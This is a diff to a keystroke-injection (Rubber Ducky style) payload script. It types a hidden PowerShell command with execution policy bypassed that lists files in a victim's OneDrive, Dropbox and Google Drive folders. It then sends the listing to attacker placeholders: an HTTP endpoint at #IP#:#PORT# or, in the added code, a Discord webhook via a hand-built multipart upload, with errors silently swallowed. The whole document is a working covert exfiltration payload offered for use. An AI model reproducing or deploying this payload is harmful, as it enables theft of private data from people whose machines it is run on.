@@ -2,8 +2,19 @@ DEFAULTDELAY 20
 DELAY 1800
 GUI r
 DELAY 700
-STRING powershell -w hidden -nop -ep bypass -c "Get-ChildItem $env:USERPROFILE -Directory -Force|Where
-STRING  Name -match 'OneDrive|Dropbox|Google Drive'|Get-ChildItem -Recurse -Depth 3 -EA 0|Select
-STRING  FullName,Length,LastWriteTime|Out-File $env:TEMP\od.txt -Encoding utf8;$w=New-Object
-STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\od.txt')|Out-Null"
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$sg=@{s='#SINK#';w='#WEBHOOK#';u='http://#IP#:#PORT#/up'};function UD($f){if(!(Test-Path
+STRING  $f)){return};if($sg.s -eq
+STRING  'discord'){$b='----bd'+[guid]::NewGuid().ToString('N');$e=[Text.Encoding]::GetEncoding('iso-88
+STRING 59-1');$n=[IO.Path]::GetFileName($f);$y=[IO.File]::ReadAllBytes($f);$h="--$b`r`nContent-Disposi
+STRING tion:
+STRING  form-data; name=`"files[0]`"; filename=`"$n`"`r`nContent-Type:
+STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
+STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
+STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
+STRING h{}}else{try{(New-Object
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};Get-ChildItem $env:USERPROFILE
+STRING  -Directory -Force|Where Name -match 'OneDrive|Dropbox|Google Drive'|Get-ChildItem -Recurse
+STRING  -Depth 3 -EA 0|Select FullName,Length,LastWriteTime|Out-File $env:TEMP\od.txt -Encoding
+STRING  utf8;UD $env:TEMP+'\od.txt'"
 ENTER
